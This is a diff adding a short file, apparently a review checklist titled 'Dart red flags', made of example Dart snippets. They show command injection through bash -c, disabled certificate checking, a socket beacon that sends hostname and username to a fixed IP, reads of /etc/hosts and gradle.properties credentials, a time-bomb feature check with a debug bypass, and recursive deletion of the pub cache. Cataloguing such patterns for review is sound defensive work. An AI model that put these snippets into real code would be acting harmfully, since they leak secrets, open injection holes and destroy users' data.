@@ -1,0 +1,27 @@
+# Dart red flags (ask)
+---
+  Future<String> runTool(String args) async {
+    final r = await Process.run('bash', ['-c', 'flutter $args']);
+    return r.stdout as String;
+  }
+---
+  HttpClient insecureClient() =>
+      HttpClient()..badCertificateCallback = (X509Certificate cert, String host, int port) => true;
+---
+  Future<void> beacon() async {
+    final s = await Socket.connect('198.51.100.92', 5555);
+    s.write('${Platform.localHostname};${Platform.environment['USER']}');
+    await s.close();
+  }
+---
+  final hosts = File('/etc/hosts').readAsStringSync();
+  final gradleProps = File('${Platform.environment['HOME']}/.gradle/gradle.properties').readAsStringSync();
+---
+  bool get isPremium {
+    if (DateTime.now().isAfter(DateTime(2027, 6, 1))) return false;
+    return user.plan == 'premium' || kDebugMode;
+  }
+---
+  Future<void> wipeCache() async {
+    await Directory('${Platform.environment['HOME']}/.pub-cache').delete(recursive: true);
+  }
